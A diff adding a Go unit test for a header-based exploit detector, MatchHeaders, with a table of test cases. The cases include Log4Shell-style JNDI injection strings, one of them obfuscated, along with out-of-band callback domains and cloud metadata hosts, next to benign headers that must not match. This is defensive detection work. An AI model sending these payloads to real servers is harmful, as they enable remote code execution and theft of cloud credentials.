@@ -78,3 +78,32 @@ func TestInjection_OnlyTheRequestCounts(t *testing.T) {
 		t.Errorf("text outside the request must not match, got %+v", got)
 	}
 }
+
+func TestMatchHeaders(t *testing.T) {
+	random := strings.Repeat("c9x2", 6)
+	for _, c := range []struct{ name, value, want string }{
+		{"User-Agent", "${jndi:ldap://x/a}", "jndi"},
+		{"X-Api-Version", "${${lower:j}ndi:ldap://x}", "jndi"},
+		{"Referer", "http://" + random + ".oast.fun/a", "callback-domain"},
+		{"X-Forwarded-Host", random + ".oastify.com", "callback-domain"},
+		{"X-Forwarded-Host", "metadata.google.internal", "cloud-metadata"},
+		{"X-Original-Url", "http://metadata.google.internal/", "cloud-metadata"},
+		// ordinary headers, and patterns that count in a request but not in a header
+		{"User-Agent", "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko)", ""},
+		{"Referer", "https://app.example.com/?next=..%2F..%2Fhome&q=union+select+1", ""},
+		{"Referer", "file:///home/me/start.html", ""},
+		{"Accept", "text/html;q=0.9,*/*;q=0.8", ""},
+		// a visitor's own credentials are not looked at
+		{"Cookie", "a=${jndi:x}", ""},
+		{"authorization", "${jndi:x}", ""},
+	} {
+		reason, ok := MatchHeaders(map[string][]string{c.name: {"", c.value}})
+		want := ""
+		if c.want != "" {
+			want = "exploit-pattern-match in request header (" + c.want + ")"
+		}
+		if reason != want || ok != (want != "") {
+			t.Errorf("%s: %s: got %q, want %q", c.name, c.value, reason, want)
+		}
+	}
+}
